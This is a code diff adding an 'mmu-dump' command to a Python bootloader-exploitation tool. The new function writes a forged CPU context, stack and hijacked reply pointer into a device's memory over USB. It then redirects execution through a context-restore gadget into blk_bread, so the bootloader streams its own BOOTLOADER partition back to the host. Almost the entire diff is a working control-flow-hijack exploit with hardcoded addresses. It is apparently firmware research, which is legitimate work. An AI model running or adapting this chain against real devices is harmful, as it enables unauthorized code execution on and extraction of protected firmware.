@@ -540,6 +540,86 @@ def action_mmu_read(port, trace=False):
     return 0
 
 
+def action_mmu_dump(port, trace=False, resume=False):
+    """MMU-on read of the BOOTLOADER partition, echoed back by LK itself.
+
+    Chain: hijacked reply -> CONTEXT_RESTORE -> eret to blk_bread with
+    x0=0xc5400000 (dest), x2=0x14000 (sector), x3=0x400 (bytes), and
+    x30 = the error-reply sender at 0xf48be174.  That sender streams 0x400
+    bytes from the pointer at 0xf4f00366 (which we set to 0xc5400000) back
+    over USB, then returns through our stack to the reset stub.
+    Read-only: no flash write is issued.
+
+    resume=True continues an already open session (no handshake, the
+    destination pointer is assumed written).
+    """
+    if resume:
+        session = Session.__new__(Session)
+        session.d = SerialDev(port)
+        session.trace = trace
+        session.scratch = (8, 0x64)
+        session.invoke = session.scratch
+    else:
+        session = Session(port, trace)
+        session.handshake()
+    ctx = bytearray(0x110)
+    for off, value in ((0x00, 0xC5400000), (0x08, 0), (0x10, 0x14000),
+                       (0x18, 0x400), (0xF0, 0xF48BE174), (0xF8, STACK_ADDR),
+                       (0x100, BLK_BREAD), (0x108, SPSR_EL1H_MASKED)):
+        struct.pack_into("<Q", ctx, off, value)
+    stack = bytearray(0x20)
+    struct.pack_into("<Q", stack, 0x08, RESET_STUB)
+    if resume:
+        session.reset_cursor()
+        cursor = 0
+    else:
+        session.enter_compressed()
+        cursor = 0
+    cursor = session.write_mem(cursor, CTX_ADDR, bytes(ctx))
+    cursor = session.write_mem(cursor, STACK_ADDR, bytes(stack))
+    cursor = session.write_mem(cursor, REPLY_PTR,
+                               struct.pack("<Q", CTX_ADDR)[:6])
+    if not resume:
+        cursor = session.write_mem(cursor, 0xF4F00366,
+                                   struct.pack("<Q", 0xC5400000)[:6])
+    session.reset_cursor()
+    print(f"[mmu] arm {TX_TRAMPOLINE:#x} <- {CONTEXT_RESTORE:#x}", flush=True)
+    try:
+        session.write_mem(0, TX_TRAMPOLINE,
+                          struct.pack("<Q", CONTEXT_RESTORE), raw=True)
+    except Exception:
+        pass
+    data = None
+    for _ in range(4):
+        try:
+            session.d.out(pkt(102, 0), timeout=5000)
+            first = session.d.inp(8, timeout=6000)
+        except Exception as exc:
+            print(f"[mmu] transport ended: {type(exc).__name__}", flush=True)
+            break
+        if first[:4] == b"\x66\x00\x00\x00":
+            continue
+        try:
+            data = first + session.d.inp(0x400 - 8, timeout=10000)
+        except Exception as exc:
+            print(f"[mmu] partial dump: {type(exc).__name__}", flush=True)
+            data = first
+        break
+    if data is None:
+        print("[mmu] no dump received")
+        return 1
+    print(f"[mmu] received {len(data)} bytes")
+    for off in range(0, min(len(data), 0x40), 16):
+        print(f"  {off:#04x}: {data[off:off + 16].hex(' ')}")
+    local = (Path(__file__).resolve().parent.parent / "firmware" /
+             "sboot.bin")
+    if local.is_file():
+        expected = local.read_bytes()[:len(data)]
+        print(f"[mmu] vs local sboot.bin: "
+              f"{'MATCH' if data == expected else 'MISMATCH'}")
+    return 0
+
+
 def main():
     ap = argparse.ArgumentParser(description=__doc__,
                                  formatter_class=argparse.RawDescriptionHelpFormatter)
@@ -557,6 +637,8 @@ def main():
     sub.add_parser("blk-write")
     sub.add_parser("blk-read")
     sub.add_parser("mmu-read")
+    dump = sub.add_parser("mmu-dump")
+    dump.add_argument("--resume", action="store_true")
     read = sub.add_parser("read")
     read.add_argument("addr", type=lambda v: int(v, 0))
     read.add_argument("length", type=lambda v: int(v, 0))
@@ -582,6 +664,8 @@ def main():
             return action_blk_read(args.port, args.trace)
         if args.cmd == "mmu-read":
             return action_mmu_read(args.port, args.trace)
+        if args.cmd == "mmu-dump":
+            return action_mmu_dump(args.port, args.trace, args.resume)
         if args.cmd == "marker":
             return action_marker(args.port, args.trace)
         return action_read(args.port, args.addr, args.length, args.compare,
